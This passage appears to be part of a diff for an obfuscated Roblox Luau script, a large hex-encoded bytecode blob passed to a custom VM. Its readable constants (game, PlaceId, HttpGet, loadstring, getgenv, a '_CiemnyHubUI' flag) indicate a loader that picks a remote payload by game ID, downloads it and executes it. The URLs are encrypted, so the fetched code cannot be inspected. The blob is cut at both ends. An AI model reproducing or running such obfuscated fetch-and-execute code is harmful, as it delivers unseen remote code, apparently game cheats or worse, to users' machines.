E90217684A03063Q001D2BB3D82C7B022Q00B033BA12044203043Q0093D82D4903043Q002CDDB940030D3Q0032EF47506741C646567E00EB5B03053Q00136187283F03043Q009E5D273303063Q0051CE3C535B4F03193Q0049AADD773C8C1CF71AFD842B7A9314F71BFE82207B8D41B14F03083Q00C42ECBB0124FA32D023Q00B87DC88F4103043Q009623731B03073Q008FD8421E7E449B03103Q0087DD1FCFC0B197CCB3DB19CED7BA97B303083Q0081CAA86DABA5C3B703043Q00125923D003073Q0086423857B8BE7403133Q003B3004BE0AA470616E695BE84BB2707B30240803083Q00555C5169DB798B41022Q00A07A824BFB4103043Q00D3B25D4003063Q00BF9DD330251C03173Q008646B43233D817E00F7AD611B40832DA5FD21328DA0CE003053Q005ABF7F947C03043Q0048863A1F03043Q007718E74E03183Q00852CA84FCF0F46DB78F11C8E1049D47FF2128C155F8E38A403073Q0071E24DC52ABC20022Q0080B50911044203043Q001417F9B003043Q00D55A7694030A3Q00732FB8500D6B3BBA554503053Q002D3B4ED43603043Q002057978303083Q00907036E3EBE64ECD03183Q00B42902F9C314E47B5AA88709E17F57AB860BE37F41F0C55A03063Q003BD3486F9CB0022Q0050851311044203043Q006086EE2803043Q004D2EE78303103Q009855A54BBF40B441B658F664AF51BA5303043Q0020DA34D603043Q007E1625A003083Q003A2E7751C891D02503193Q002C8D3DA9BAF26778D869F9FDE96673DB62F5FFEC61658025AD03073Q00564BEC50CCC9DD03043Q005C407A8003063Q00EB122117E59E03093Q0065B4C8AD55A8D2BA5C03043Q00DB30DAA103043Q00D470684103073Q008084111C29BB2F03133Q0006330B3F2Q4E2708334B0420153B514F3E133B03053Q003D6152665A030B3Q00E40DE8CCA817F387EB17FB03043Q00A987629A03053Q007063612Q6C03043Q007479706503053Q00DF762658F803073Q00A8AB1744349D5303073Q0067657467656E7603083Q00F264FBAE312488FA03073Q00E7941195CD454D030C3Q005F4369656D6E79487562554903043Q0067616D6503073Q00506C616365496403063Q0047616D65496403053Q007072696E7403063Q00666F726D6174031C3Q00BBA4CEFE5AF199E9D0EF51C2C08BC8FA53F68EA087BE44BFC8E2D4B203063Q009FE0C7A79B3703043Q004E616D6503043Q005061746800CB012Q00122F3Q00013Q00200C5Q000200122F000100013Q00200C00010001000300122F000200013Q00200C00020002000400122F000300053Q0006570003000A0001000100045D3Q000A000100122F000300063Q00062Q0003000F00013Q00045D3Q000F000100200C000400030007000657000400100001000100045D3Q0010000100024600045Q00122F000500083Q00200C00050005000900122F000600083Q00200C00060006000A00062E00070001000100062Q00203Q00064Q00208Q00203Q00044Q00203Q00014Q00203Q00024Q00203Q00054Q002A000800073Q0012180009000B3Q001218000A000C4Q00050008000A00022Q002600093Q00092Q0026000A3Q00022Q002A000B00073Q001218000C000E3Q001218000D000F4Q0005000B000D00022Q002A000C00073Q001218000D00103Q001218000E00114Q0005000C000E00022Q0011000A000B000C2Q002A000B00073Q001218000C00123Q001218000D00134Q0005000B000D00022Q002A000C00073Q001218000D00143Q001218000E00154Q0005000C000E00022Q0011000A000B000C0010480009000D000A2Q0026000A3Q00022Q002A000B00073Q001218000C00173Q001218000D00184Q0005000B000D00022Q002A000C00073Q001218000D00193Q001218000E001A4Q0005000C000E00022Q0011000A000B000C2Q002A000B00073Q001218000C001B3Q001218000D001C4Q0005000B000D00022Q002A000C00073Q001218000D001D3Q001218000E001E4Q0005000C000E00022Q0011000A000B000C00104800090016000A2Q0026000A3Q00022Q002A000B00073Q001218000C00203Q001218000D00214Q0005000B000D00022Q002A000C00073Q001218000D00223Q001218000E00234Q0005000C000E00022Q0011000A000B000C2Q002A000B00073Q001218000C00243Q001218000D00254Q0005000B000D00022Q002A000C00073Q001218000D00263Q001218000E00274Q0005000C000E00022Q0011000A000B000C0010480009001F000A2Q0026000A3Q00022Q002A000B00073Q001218000C00293Q001218000D002A4Q0005000B000D00022Q002A000C00073Q001218000D002B3Q001218000E002C4Q0005000C000E00022Q0011000A000B000C2Q002A000B00073Q001218000C002D3Q001218000D002E4Q0005000B000D00022Q002A000C00073Q001218000D002F3Q001218000E00304Q0005000C000E00022Q0011000A000B000C00104800090028000A2Q0026000A3Q00022Q002A000B00073Q001218000C00323Q001218000D00334Q0005000B000D00022Q002A000C00073Q001218000D00343Q001218000E00354Q0005000C000E00022Q0011000A000B000C2Q002A000B00073Q001218000C00363Q001218000D00374Q0005000B000D00022Q002A000C00073Q001218000D00383Q001218000E00394Q0005000C000E00022Q0011000A000B000C00104800090031000A2Q0026000A3Q00022Q002A000B00073Q001218000C003B3Q001218000D003C4Q0005000B000D00022Q002A000C00073Q001218000D003D3Q001218000E003E4Q0005000C000E00022Q0011000A000B000C2Q002A000B00073Q001218000C003F3Q001218000D00404Q0005000B000D00022Q002A000C00073Q001218000D00413Q001218000E00424Q0005000C000E00022Q0011000A000B000C0010480009003A000A2Q0026000A3Q00022Q002A000B00073Q001218000C00443Q001218000D00454Q0005000B000D00022Q002A000C00073Q001218000D00463Q001218000E00474Q0005000C000E00022Q0011000A000B000C2Q002A000B00073Q001218000C00483Q001218000D00494Q0005000B000D00022Q002A000C00073Q001218000D004A3Q001218000E004B4Q0005000C000E00022Q0011000A000B000C00104800090043000A2Q0026000A3Q00022Q002A000B00073Q001218000C004D3Q001218000D004E4Q0005000B000D00022Q002A000C00073Q001218000D004F3Q001218000E00504Q0005000C000E00022Q0011000A000B000C2Q002A000B00073Q001218000C00513Q001218000D00524Q0005000B000D00022Q002A000C00073Q001218000D00533Q001218000E00544Q0005000C000E00022Q0011000A000B000C0010480009004C000A2Q0026000A3Q00022Q002A000B00073Q001218000C00563Q001218000D00574Q0005000B000D00022Q002A000C00073Q001218000D00583Q001218000E00594Q0005000C000E00022Q0011000A000B000C2Q002A000B00073Q001218000C005A3Q001218000D005B4Q0005000B000D00022Q002A000C00073Q001218000D005C3Q001218000E005D4Q0005000C000E00022Q0011000A000B000C00104800090055000A2Q0026000A3Q00082Q0026000B3Q00022Q002A000C00073Q001218000D005F3Q001218000E00604Q0005000C000E00022Q002A000D00073Q001218000E00613Q001218000F00624Q0005000D000F00022Q0011000B000C000D2Q002A000C00073Q001218000D00633Q001218000E00644Q0005000C000E00022Q002A000D00073Q001218000E00653Q001218000F00664Q0005000D000F00022Q0011000B000C000D001048000A005E000B2Q0026000B3Q00022Q002A000C00073Q001218000D00683Q001218000E00694Q0005000C000E00022Q002A000D00073Q001218000E006A3Q001218000F006B4Q0005000D000F00022Q0011000B000C000D2Q002A000C00073Q001218000D006C3Q001218000E006D4Q0005000C000E00022Q002A000D00073Q001218000E006E3Q001218000F006F4Q0005000D000F00022Q0011000B000C000D001048000A0067000B2Q0026000B3Q00022Q002A000C00073Q001218000D00713Q001218000E00724Q0005000C000E00022Q002A000D00073Q001218000E00733Q001218000F00744Q0005000D000F00022Q0011000B000C000D2Q002A000C00073Q001218000D00753Q001218000E00764Q0005000C000E00022Q002A000D00073Q001218000E00773Q001218000F00784Q0005000D000F00022Q0011000B000C000D001048000A0070000B2Q0026000B3Q00022Q002A000C00073Q001218000D007A3Q001218000E007B4Q0005000C000E00022Q002A000D00073Q001218000E007C3Q001218000F007D4Q0005000D000F00022Q0011000B000C000D2Q002A000C00073Q001218000D007E3Q001218000E007F4Q0005000C000E00022Q002A000D00073Q001218000E00803Q001218000F00814Q0005000D000F00022Q0011000B000C000D001048000A0079000B2Q0026000B3Q00022Q002A000C00073Q001218000D00833Q001218000E00844Q0005000C000E00022Q002A000D00073Q001218000E00853Q001218000F00864Q0005000D000F00022Q0011000B000C000D2Q002A000C00073Q001218000D00873Q001218000E00884Q0005000C000E00022Q002A000D00073Q001218000E00893Q001218000F008A4Q0005000D000F00022Q0011000B000C000D001048000A0082000B2Q0026000B3Q00022Q002A000C00073Q001218000D008C3Q001218000E008D4Q0005000C000E00022Q002A000D00073Q001218000E008E3Q001218000F008F4Q0005000D000F00022Q0011000B000C000D2Q002A000C00073Q001218000D00903Q001218000E00914Q0005000C000E00022Q002A000D00073Q001218000E00923Q001218000F00934Q0005000D000F00022Q0011000B000C000D001048000A008B000B2Q0026000B3Q00022Q002A000C00073Q001218000D00953Q001218000E00964Q0005000C000E00022Q002A000D00073Q001218000E00973Q001218000F00984Q0005000D000F00022Q0011000B000C000D2Q002A000C00073Q001218000D00993Q001218000E009A4Q0005000C000E00022Q002A000D00073Q001218000E009B3Q001218000F009C4Q0005000D000F00022Q0011000B000C000D001048000A0094000B2Q0026000B3Q00022Q002A000C00073Q001218000D009E3Q001218000E009F4Q0005000C000E00022Q002A000D00073Q001218000E00A03Q001218000F00A14Q0005000D000F00022Q0011000B000C000D2Q002A000C00073Q001218000D00A23Q001218000E00A34Q0005000C000E00022Q002A000D00073Q001218000E00A43Q001218000F00A54Q0005000D000F00022Q0011000B000C000D001048000A009D000B2Q0026000B3Q00022Q002A000C00073Q001218000D00A63Q001218000E00A74Q0005000C000E00022Q002A000D00073Q001218000E00A83Q001218000F00A94Q0005000D000F00022Q0011000B000C000D2Q002A000C00073Q001218000D00AA3Q001218000E00AB4Q0005000C000E00022Q002A000D00073Q001218000E00AC3Q001218000F00AD4Q0005000D000F00022Q0011000B000C000D00062E000C0002000100022Q00203Q00084Q00203Q00074Q002A000D000C4Q002A000E00073Q001218000F00AE3Q001218001000AF4Q001D000E00104Q004E000D3Q000200062Q000D00AD2Q013Q00045D3Q00AD2Q0100122F000E00B04Q002A000F000D4Q0058000E0002000F00062Q000E00AD2Q013Q00045D3Q00AD2Q0100122F001000B14Q002A0011000F4Q00060010000200022Q002A001100073Q001218001200B23Q001218001300B34Q000500110013000200062C001000AD2Q01001100045D3Q00AD2Q0100122F001000B13Q00122F001100B44Q00060010000200022Q002A001100073Q001218001200B53Q001218001300B64Q000500110013000200062C001000AD2Q01001100045D3Q00AD2Q0100122F001000B44Q000A001000010002001048001000B7000F00122F000E00B83Q00200C000E000E00B92Q003B000E0009000E000657000E00B82Q01000100045D3Q00B82Q0100122F000E00B83Q00200C000E000E00BA2Q003B000E000A000E000657000E00B82Q01000100045D3Q00B82Q012Q002A000E000B3Q00122F000F00BB3Q00122F001000013Q00200C0010001000BC2Q002A001100073Q001218001200BD3Q001218001300BE4Q000500110013000200200C0012000E00BF00200C0013000E00C02Q001D001000134Q004B000F3Q00012Q002A000F000C3Q00200C0010000E00C02Q0006000F0002000200062Q000F00CA2Q013Q00045D3Q00CA2Q012Q002A0010000F4Q00130010000100012Q000F3Q00013Q00033Q00043Q00026Q00F041028Q00026Q00F03F027Q004002183Q00204700023Q00010020470001000100012Q002A3Q00023Q001218000200023Q001218000300033Q000E030002000900013Q00045D3Q00090001000E19000200160001000100045D3Q0016000100204700043Q00040020470005000100040006370004000E0001000500045D3Q000E00012Q00340002000200032Q002500063Q00040020280006000600042Q00250007000100050020280007000700040020150003000300042Q002A000100074Q002A3Q00063Q00045D3Q000500012Q0051000200024Q000F3Q00017Q00023Q00026Q00F03F026Q00704002264Q002600025Q001218000300014Q001A00045Q001218000500013Q0004270003002100012Q003900076Q002A000800024Q0039000900014Q0039000A00024Q0039000B00034Q0039000C00044Q002A000D6Q002A000E00063Q002004000F000600012Q001D000C000F4Q004E000B3Q00022Q0039000C00034Q0039000D00044Q002A000E00014Q001A000F00014Q0053000F0006000F001044000F0001000F2Q001A001000014Q00530010000600100010440010000100100020040010001000012Q001D000D00104Q0016000C6Q004E000A3Q0002002047000A000A00022Q00240009000A4Q004B00073Q00010004550003000500012Q0039000300054Q002A000400024Q005E000300044Q000E00036Q000F3Q00017Q000E3Q0003053Q007063612Q6C03043Q007479706503063Q00BF3AB942C95003083Q0069CC4ECB2BA7377E028Q0003043Q007761726E03063Q00737472696E6703063Q00666F726D6174031F3Q009EA92A1B1E0ADE1FB2BE25235322C658A9AF275E070B8757A0BE20165341D403083Q0031C5CA437E7364A7030A3Q006C6F6164737472696E6703243Q000C58D62C8D5847794CCB2FBD167D3856CF208C531E3249CD26921657391B9A3ADA161B2403073Q003E573BBF49E03603083Q00746F737472696E6701374Q003900016Q002A00026Q001000010001000200122F000200013Q00062E00033Q000100012Q00203Q00014Q005800020002000300062Q0002001500013Q00045D3Q0015000100122F000400024Q002A000500034Q00060004000200022Q0039000500013Q001218000600033Q001218000700044Q000500050007000200062C000400150001000500045D3Q001500012Q001A000400033Q002643000400210001000500045D3Q0021000100122F000400063Q00122F000500073Q00200C0005000500082Q0039000600013Q001218000700093Q0012180008000A4Q00050006000800022Q002A000700014Q001D000500074Q004B00043Q00012Q0059000400044Q0051000400023Q00122F0004000B4Q002A000500034Q0058000400020005000657000400350001000100045D3Q0035000100122F000600063Q00122F000700073Q00200C0007000700082Q0039000800013Q0012180009000C3Q001218000A000D4Q00050008000A00022Q002A00095Q00122F000A000E4Q002A000B00054Q0024000A000B4Q001600076Q004B00063Q00012Q0059000600064Q0051000600024Q0051000400024Q000F3Q00013Q00013Q00023Q0003043Q0067616D6503073Q00482Q747047657400063Q00122F3Q00013Q0020325Q00022Q003900026Q005E3Q00024Q000E8Q000F3Q00017Q00", GetFEnv(), ...);
+return VMCall("LOL!D23Q0003063Q00737472696E6703043Q006368617203043Q00627974652Q033Q0073756203053Q0062697433322Q033Q0062697403043Q0062786F7203053Q007461626C6503063Q00636F6E63617403063Q00696E73657274033D3Q00D9D7CF35F5E18851C3C2CC6BE1B2D316C4C1CE36E3A9C411DFD7DE2BF2F5C411DC8CD82CE3B6C907C6D7DD6AE5B2C213DFDA9621EFA8D351DCC2D22BA903083Q007EB1A3BB4586DBA7022Q00E05FA768E04103043Q000DCC27C003053Q009C43AD4AA5031E3Q0007A25913AE66763BA04C04FC125435BE471FB2210607BE4403B027523BA503073Q002654D72976DC4603043Q006017361A03053Q009E3076427203143Q00AC251D3360EAA9F974426526F7A8F3775E3A66A403073Q009BCB44705613C5028052E3678281D84203043Q0068DC3BF903083Q009826BD569C201885030C3Q00CF43A247F017A648BC72A04103043Q00269C37C703043Q00987C682003083Q0023C81D1C4873149A03193Q001EBEDCDA9E636549E88688D57C6349E88688DC7A6657B3C4DE03073Q005479DFB1BFED4C0240DC1E7221BFD64203043Q009557C4A503083Q00A1DB36A9C05A305003093Q00615B10205B51082A5D03043Q004529226003043Q008CC2C30203063Q004BDCA3B76A6203193Q0005BB8632CA4DEBDB678956EADD658B55ECDD6E8F53F48722D803053Q00B962DAEB570200B6270BA29DDE4203043Q00E53D2AE303063Q00CAAB5C4786BE030D3Q001AC923873D810D8620CC2D843A03043Q00E849A14C03043Q008BD8565503053Q007EDBB9223D03193Q000BCF53776D38A2B458980A2Q2B27AAB4599B0C202A39FFF20D03083Q00876CAE3E121E1793023Q00F69E06A14103043Q0098E827CE03083Q00A7D6894AAB78CE5303103Q00A6E52059FDB5CBDD2B4EECA299E9720F03063Q00C7EB90523D9803043Q003717AD2303043Q004B6776D903133Q00C0557D11AA519600224CEB4D950D215AB50BC603063Q007EA7341074D90240178BE03216D24203043Q00E62F2D8503073Q009CA84E40E0D47903173Q005EB7E5E00EE9ADDA14AEACC047FAADCB47C8AADC02FDB103043Q00AE678EC503043Q0066294B3003073Q009836483F58453E03183Q00D3C5E359C78BB9058190B80E849CB80E839CBE099AC8FB5D03043Q003CB4A48E020016B2E3D9C3DC4203043Q00765F082C03073Q0072383E6549478D03173Q00E1B09BEAB1EED3D0ABA9D2CAF8FDD3C1F8CFD4D6BDFACF03043Q00A4D889BB03043Q00E2E725BA03073Q006BB28651D2C69E03183Q003F0F8FC3B97759DB93FE6E5CD29EFC6A59DA96FF760297C703053Q00CA586EE2A602C0A9121903B9D04203043Q00ED0E8FF203053Q00AAA36FE297030A3Q003931BE3E0E073C1F33BA03073Q00497150D2582E5703043Q00B12DD91A03053Q0087E14CAD7203183Q001DEC2QB5BFF2F049B8ECE7FEEFF042BAEEE0FCEAE916F8B903073Q00C77A8DD8D0CCDD024004F76561AFDE4203043Q0083DC1DF503063Q0096CDBD70901803103Q000785AC47019C13112988FF68118D1D2Q03083Q007045E4DF2C64E87103043Q00E41E13DB03073Q00E6B47F67B3D61C03193Q008B045243F70EB1DF510613B015B0D4520D1FB210B7C2094A4703073Q0080EC653F268421024085DA86A738DD4203043Q0082A81C4103073Q00AFCCC97124D68B030B3Q0073C326CF4446C275F9034003053Q006427AC55BC03043Q009D79AD8803053Q0053CD18D9E003193Q00E1C4C038F58A9C6FBE909C6BB093996DB4929B6BBF8BC128E703043Q005D86A5AD023Q00447CE1C64103043Q0090F3CCC703083Q001EDE92A1A25AAED2031E3Q00D65B600FF70E4005F24B624AD15C7103EB477E0DA57D7907F042711EEA5C03043Q006A852E1003043Q00682167F403063Q00203840139C3A03143Q005DC9E85349BDD20898B7050FA0D3029BAB5A4FF303073Q00E03AA885363A92022Q0048BDE2AC034203043Q00775746F803083Q006B39362B9D15E6E7030C3Q00E89F14F4B59CCED5CB34F2BE03073Q00AFBBEB7195D9BC03043Q000CAE954403073Q00185CCFE12C831903193Q004CD2B54908321A83EF1B4C251B84E81B4C2A1A85EA0217684A03063Q001D2BB3D82C7B022Q0090FEB955F64103043Q0093D82D4903043Q002CDDB94003093Q0029FE585A6112EF474B03053Q00136187283F03043Q009E5D273303063Q0051CE3C535B4F03193Q0049AADD773C8C1CF41EFB842279911FF318FD89247E8D41B14F03083Q00C42ECBB0124FA32D022Q00B033BA12044203043Q009623731B03073Q008FD8421E7E449B030D3Q0099C002C4D1E3F6EFA3C50CC7D603083Q0081CAA86DABA5C3B703043Q00125923D003073Q0086423857B8BE7403193Q003B3004BE0AA4706668675DE24CBB786669645BE94DA52D203D03083Q00555C5169DB798B41023Q00B87DC88F4103043Q00D3B25D4003063Q00BF9DD330251C03103Q00F20AE6183FCD5FD90529CB1AE6057A8D03053Q005ABF7F947C03043Q0048863A1F03043Q007718E74E03133Q00852CA84FCF0F40D67FFD188F1248D363A95FDD03073Q0071E24DC52ABC20022Q00A07A824BFB4103043Q001417F9B003043Q00D55A769403173Q000277F478445C26A0450D5220F442455E6E92595F5E3DA003053Q002D3B4ED43603043Q002057978303083Q00907036E3EBE64ECD03183Q00B42902F9C314E4715AA88609E37059AE8703E37D41F0C55A03063Q003BD3486F9CB0022Q0080B50911044203043Q006086EE2803043Q004D2EE783030A3Q009255BA46FA64A34EB95C03043Q0020DA34D603043Q007E1625A003083Q003A2E7751C891D02503183Q002C8D3DA9BAF26178D9642QFBEF6173DB66FCF9EA7827993103073Q00564BEC50CCC9DD022Q0050851311044203043Q005C407A8003063Q00EB122117E59E03103Q0072BBD2B055AEC3BA5CB6819F45BFCDA803043Q00DB30DAA103043Q00D470684103073Q008084111C29BB2F03193Q0006330B3F2Q4E63556E045466526A0556605F6C0C567C0A2F5C03053Q003D6152665A022Q0060104012044203043Q00822FA64E03083Q0069CC4ECB2BA7377E030B3Q0091A5300D5305C91180AD2403083Q0031C5CA437E7364A703043Q00075ACB2103073Q003E573BBF49E03603193Q00E003F7CCF44DAB9BBF57AB9FB154AE99B555AC9FBE4CF6DCE603043Q00A987629A03043Q00E576295103073Q00A8AB1744349D5303093Q00C17FFCBB203F94F57D03073Q00E7941195CD454D03043Q00B0A6D3F303063Q009FE0C7A79B3703133Q00F0F231D7E4BC29DCFEE539C0E4F2309CFBE63D03043Q00B297935C030B3Q00B4EA6BF0A6DEBEAB75E0E803063Q00ABD78519958903053Q007063612Q6C03043Q007479706503053Q00F5C930F6EA03083Q002281A8529A8F509C03073Q0067657467656E7603083Q0083A73D085C47868B03073Q00E9E5D2536B282E030C3Q005F4369656D6E79487562554903043Q0067616D6503073Q00506C616365496403063Q0047616D65496403053Q007072696E7403063Q00666F726D6174031C3Q00FA413BD308CF5B7CC111C77F72FA0AC0463BD802810721964D84517B03053Q0065A12252B603043Q004E616D6503043Q005061746800F3012Q0012283Q00013Q0020125Q0002001228000100013Q002012000100010003001228000200013Q002012000200020004001228000300053Q0006590003000A000100010004553Q000A0001001228000300063Q00063E0003000F00013Q0004553Q000F000100201200040003000700065900040010000100010004553Q0010000100021600045Q001228000500083Q002012000500050009001228000600083Q00201200060006000A00064200070001000100062Q000D3Q00064Q000D8Q000D3Q00044Q000D3Q00014Q000D3Q00024Q000D3Q00054Q000E000800073Q00125C0009000B3Q00125C000A000C4Q00440008000A00022Q001500093Q000A2Q0015000A3Q00022Q000E000B00073Q00125C000C000E3Q00125C000D000F4Q0044000B000D00022Q000E000C00073Q00125C000D00103Q00125C000E00114Q0044000C000E00022Q000F000A000B000C2Q000E000B00073Q00125C000C00123Q00125C000D00134Q0044000B000D00022Q000E000C00073Q00125C000D00143Q00125C000E00154Q0044000C000E00022Q000F000A000B000C00105D0009000D000A2Q0015000A3Q00022Q000E000B00073Q00125C000C00173Q00125C000D00184Q0044000B000D00022Q000E000C00073Q00125C000D00193Q00125C000E001A4Q0044000C000E00022Q000F000A000B000C2Q000E000B00073Q00125C000C001B3Q00125C000D001C4Q0044000B000D00022Q000E000C00073Q00125C000D001D3Q00125C000E001E4Q0044000C000E00022Q000F000A000B000C00105D00090016000A2Q0015000A3Q00022Q000E000B00073Q00125C000C00203Q00125C000D00214Q0044000B000D00022Q000E000C00073Q00125C000D00223Q00125C000E00234Q0044000C000E00022Q000F000A000B000C2Q000E000B00073Q00125C000C00243Q00125C000D00254Q0044000B000D00022Q000E000C00073Q00125C000D00263Q00125C000E00274Q0044000C000E00022Q000F000A000B000C00105D0009001F000A2Q0015000A3Q00022Q000E000B00073Q00125C000C00293Q00125C000D002A4Q0044000B000D00022Q000E000C00073Q00125C000D002B3Q00125C000E002C4Q0044000C000E00022Q000F000A000B000C2Q000E000B00073Q00125C000C002D3Q00125C000D002E4Q0044000B000D00022Q000E000C00073Q00125C000D002F3Q00125C000E00304Q0044000C000E00022Q000F000A000B000C00105D00090028000A2Q0015000A3Q00022Q000E000B00073Q00125C000C00323Q00125C000D00334Q0044000B000D00022Q000E000C00073Q00125C000D00343Q00125C000E00354Q0044000C000E00022Q000F000A000B000C2Q000E000B00073Q00125C000C00363Q00125C000D00374Q0044000B000D00022Q000E000C00073Q00125C000D00383Q00125C000E00394Q0044000C000E00022Q000F000A000B000C00105D00090031000A2Q0015000A3Q00022Q000E000B00073Q00125C000C003B3Q00125C000D003C4Q0044000B000D00022Q000E000C00073Q00125C000D003D3Q00125C000E003E4Q0044000C000E00022Q000F000A000B000C2Q000E000B00073Q00125C000C003F3Q00125C000D00404Q0044000B000D00022Q000E000C00073Q00125C000D00413Q00125C000E00424Q0044000C000E00022Q000F000A000B000C00105D0009003A000A2Q0015000A3Q00022Q000E000B00073Q00125C000C00443Q00125C000D00454Q0044000B000D00022Q000E000C00073Q00125C000D00463Q00125C000E00474Q0044000C000E00022Q000F000A000B000C2Q000E000B00073Q00125C000C00483Q00125C000D00494Q0044000B000D00022Q000E000C00073Q00125C000D004A3Q00125C000E004B4Q0044000C000E00022Q000F000A000B000C00105D00090043000A2Q0015000A3Q00022Q000E000B00073Q00125C000C004D3Q00125C000D004E4Q0044000B000D00022Q000E000C00073Q00125C000D004F3Q00125C000E00504Q0044000C000E00022Q000F000A000B000C2Q000E000B00073Q00125C000C00513Q00125C000D00524Q0044000B000D00022Q000E000C00073Q00125C000D00533Q00125C000E00544Q0044000C000E00022Q000F000A000B000C00105D0009004C000A2Q0015000A3Q00022Q000E000B00073Q00125C000C00563Q00125C000D00574Q0044000B000D00022Q000E000C00073Q00125C000D00583Q00125C000E00594Q0044000C000E00022Q000F000A000B000C2Q000E000B00073Q00125C000C005A3Q00125C000D005B4Q0044000B000D00022Q000E000C00073Q00125C000D005C3Q00125C000E005D4Q0044000C000E00022Q000F000A000B000C00105D00090055000A2Q0015000A3Q00022Q000E000B00073Q00125C000C005F3Q00125C000D00604Q0044000B000D00022Q000E000C00073Q00125C000D00613Q00125C000E00624Q0044000C000E00022Q000F000A000B000C2Q000E000B00073Q00125C000C00633Q00125C000D00644Q0044000B000D00022Q000E000C00073Q00125C000D00653Q00125C000E00664Q0044000C000E00022Q000F000A000B000C00105D0009005E000A2Q0015000A3Q00092Q0015000B3Q00022Q000E000C00073Q00125C000D00683Q00125C000E00694Q0044000C000E00022Q000E000D00073Q00125C000E006A3Q00125C000F006B4Q0044000D000F00022Q000F000B000C000D2Q000E000C00073Q00125C000D006C3Q00125C000E006D4Q0044000C000E00022Q000E000D00073Q00125C000E006E3Q00125C000F006F4Q0044000D000F00022Q000F000B000C000D00105D000A0067000B2Q0015000B3Q00022Q000E000C00073Q00125C000D00713Q00125C000E00724Q0044000C000E00022Q000E000D00073Q00125C000E00733Q00125C000F00744Q0044000D000F00022Q000F000B000C000D2Q000E000C00073Q00125C000D00753Q00125C000E00764Q0044000C000E00022Q000E000D00073Q00125C000E00773Q00125C000F00784Q0044000D000F00022Q000F000B000C000D00105D000A0070000B2Q0015000B3Q00022Q000E000C00073Q00125C000D007A3Q00125C000E007B4Q0044000C000E00022Q000E000D00073Q00125C000E007C3Q00125C000F007D4Q0044000D000F00022Q000F000B000C000D2Q000E000C00073Q00125C000D007E3Q00125C000E007F4Q0044000C000E00022Q000E000D00073Q00125C000E00803Q00125C000F00814Q0044000D000F00022Q000F000B000C000D00105D000A0079000B2Q0015000B3Q00022Q000E000C00073Q00125C000D00833Q00125C000E00844Q0044000C000E00022Q000E000D00073Q00125C000E00853Q00125C000F00864Q0044000D000F00022Q000F000B000C000D2Q000E000C00073Q00125C000D00873Q00125C000E00884Q0044000C000E00022Q000E000D00073Q00125C000E00893Q00125C000F008A4Q0044000D000F00022Q000F000B000C000D00105D000A0082000B2Q0015000B3Q00022Q000E000C00073Q00125C000D008C3Q00125C000E008D4Q0044000C000E00022Q000E000D00073Q00125C000E008E3Q00125C000F008F4Q0044000D000F00022Q000F000B000C000D2Q000E000C00073Q00125C000D00903Q00125C000E00914Q0044000C000E00022Q000E000D00073Q00125C000E00923Q00125C000F00934Q0044000D000F00022Q000F000B000C000D00105D000A008B000B2Q0015000B3Q00022Q000E000C00073Q00125C000D00953Q00125C000E00964Q0044000C000E00022Q000E000D00073Q00125C000E00973Q00125C000F00984Q0044000D000F00022Q000F000B000C000D2Q000E000C00073Q00125C000D00993Q00125C000E009A4Q0044000C000E00022Q000E000D00073Q00125C000E009B3Q00125C000F009C4Q0044000D000F00022Q000F000B000C000D00105D000A0094000B2Q0015000B3Q00022Q000E000C00073Q00125C000D009E3Q00125C000E009F4Q0044000C000E00022Q000E000D00073Q00125C000E00A03Q00125C000F00A14Q0044000D000F00022Q000F000B000C000D2Q000E000C00073Q00125C000D00A23Q00125C000E00A34Q0044000C000E00022Q000E000D00073Q00125C000E00A43Q00125C000F00A54Q0044000D000F00022Q000F000B000C000D00105D000A009D000B2Q0015000B3Q00022Q000E000C00073Q00125C000D00A73Q00125C000E00A84Q0044000C000E00022Q000E000D00073Q00125C000E00A93Q00125C000F00AA4Q0044000D000F00022Q000F000B000C000D2Q000E000C00073Q00125C000D00AB3Q00125C000E00AC4Q0044000C000E00022Q000E000D00073Q00125C000E00AD3Q00125C000F00AE4Q0044000D000F00022Q000F000B000C000D00105D000A00A6000B2Q0015000B3Q00022Q000E000C00073Q00125C000D00B03Q00125C000E00B14Q0044000C000E00022Q000E000D00073Q00125C000E00B23Q00125C000F00B34Q0044000D000F00022Q000F000B000C000D2Q000E000C00073Q00125C000D00B43Q00125C000E00B54Q0044000C000E00022Q000E000D00073Q00125C000E00B63Q00125C000F00B74Q0044000D000F00022Q000F000B000C000D00105D000A00AF000B2Q0015000B3Q00022Q000E000C00073Q00125C000D00B83Q00125C000E00B94Q0044000C000E00022Q000E000D00073Q00125C000E00BA3Q00125C000F00BB4Q0044000D000F00022Q000F000B000C000D2Q000E000C00073Q00125C000D00BC3Q00125C000E00BD4Q0044000C000E00022Q000E000D00073Q00125C000E00BE3Q00125C000F00BF4Q0044000D000F00022Q000F000B000C000D000642000C0002000100022Q000D3Q00084Q000D3Q00074Q000E000D000C4Q000E000E00073Q00125C000F00C03Q00125C001000C14Q004F000E00104Q0001000D3Q000200063E000D00D52Q013Q0004553Q00D52Q01001228000E00C24Q000E000F000D4Q0008000E0002000F00063E000E00D52Q013Q0004553Q00D52Q01001228001000C34Q000E0011000F4Q003B0010000200022Q000E001100073Q00125C001200C43Q00125C001300C54Q004400110013000200062E001000D52Q0100110004553Q00D52Q01001228001000C33Q001228001100C64Q003B0010000200022Q000E001100073Q00125C001200C73Q00125C001300C84Q004400110013000200062E001000D52Q0100110004553Q00D52Q01001228001000C64Q000600100001000200105D001000C9000F001228000E00CA3Q002012000E000E00CB2Q0019000E0009000E000659000E00E02Q0100010004553Q00E02Q01001228000E00CA3Q002012000E000E00CC2Q0019000E000A000E000659000E00E02Q0100010004553Q00E02Q012Q000E000E000B3Q001228000F00CD3Q001228001000013Q0020120010001000CE2Q000E001100073Q00125C001200CF3Q00125C001300D04Q00440011001300020020120012000E00D10020120013000E00D22Q004F001000134Q0011000F3Q00012Q000E000F000C3Q0020120010000E00D22Q003B000F0002000200063E000F00F22Q013Q0004553Q00F22Q012Q000E0010000F4Q00200010000100012Q00073Q00013Q00033Q00043Q00026Q00F041028Q00026Q00F03F027Q004002183Q00201D00023Q000100201D0001000100012Q000E3Q00023Q00125C000200023Q00125C000300033Q000E210002000900013Q0004553Q00090001000E4700020016000100010004553Q0016000100201D00043Q000400201D00050001000400062C0004000E000100050004553Q000E00012Q000A0002000200032Q001C00063Q00040020050006000600042Q001C0007000100050020050007000700040020260003000300042Q000E000100074Q000E3Q00063Q0004553Q000500012Q001E000200024Q00073Q00017Q00023Q00026Q00F03F026Q00704002264Q001500025Q00125C000300014Q004C00045Q00125C000500013Q00044A0003002100012Q005400076Q000E000800024Q0054000900014Q0054000A00024Q0054000B00034Q0054000C00044Q000E000D6Q000E000E00063Q002034000F000600012Q004F000C000F4Q0001000B3Q00